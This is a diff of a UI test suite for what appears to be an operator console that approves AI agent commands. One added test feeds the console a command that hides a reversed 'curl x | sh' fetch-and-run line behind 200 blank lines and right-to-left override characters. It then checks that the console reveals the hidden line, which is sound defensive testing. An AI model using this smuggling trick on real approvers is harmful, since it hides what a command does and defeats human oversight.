@@ -292,28 +292,29 @@ test('a pasted token goes to the daemon, the message carries a masked chip, and 
   await expect(box(page).locator('[data-mention="{{secret:3}}"]')).toHaveCount(0);
 });
 
+const APPROVAL = {
+  id: 'a1',
+  action_log_id: null,
+  session_id: 's1',
+  kind: 'command',
+  summary: 'Run pnpm test',
+  status: 'pending',
+  requested_at: NOW,
+  decided_at: null,
+  target: null,
+  command: 'pnpm test',
+  subagent_id: null,
+  trust_cli: null,
+};
+
 test('an Approval that comes in while the operator types is held until a pause', async ({ page }) => {
   let release: () => void = () => undefined;
   const arrived = new Promise<void>((done) => {
     release = done;
   });
-  const approval = {
-    id: 'a1',
-    action_log_id: null,
-    session_id: 's1',
-    kind: 'command',
-    summary: 'Run pnpm test',
-    status: 'pending',
-    requested_at: NOW,
-    decided_at: null,
-    target: null,
-    command: 'pnpm test',
-    subagent_id: null,
-    trust_cli: null,
-  };
   await page.route(/\/api\/approvals/, async (route) => {
     await arrived;
-    return route.fulfill({ json: { data: [approval] } });
+    return route.fulfill({ json: { data: [APPROVAL] } });
   });
   await open(page, { state: 'working' });
   await box(page).click();
@@ -326,6 +327,21 @@ test('an Approval that comes in while the operator types is held until a pause',
   // A pause lets it go.
   await expect(card).not.toHaveAttribute('data-held', '', { timeout: 5000 });
   await expect(card.getByRole('button', { name: 'Deny' })).toBeEnabled();
+});
+
+test('an Approval keeps nothing of its command out of sight', async ({ page }) => {
+  const command = `pnpm test${'\n'.repeat(200)}echo \u202egnp.x ;hs | x lruc\u202c`;
+  await page.route(/\/api\/approvals/, (route) =>
+    route.fulfill({ json: { data: [{ ...APPROVAL, summary: `Run ${command}`, command }] } }),
+  );
+  await open(page, { state: 'working' });
+  const card = page.locator('li[data-approval-id]');
+  const shown = '[199 blank lines]\necho \\u202egnp.x ;hs | x lruc\\u202c';
+  await expect(card.locator('p').first()).toHaveText(`Run pnpm test\n${shown}`, { useInnerText: true });
+  await expect(card.locator('pre')).toContainText('[199 blank lines]');
+  const words = card.locator('pre').getByText('\\u202e');
+  await expect(words).toBeInViewport();
+  expect(await words.evaluate((line) => (line.closest('pre') as HTMLElement).scrollTop)).toBe(0);
 });
 
 test('an attached SVG shows its picture, and opened by itself it reads nothing of the console', async ({ page }) => {
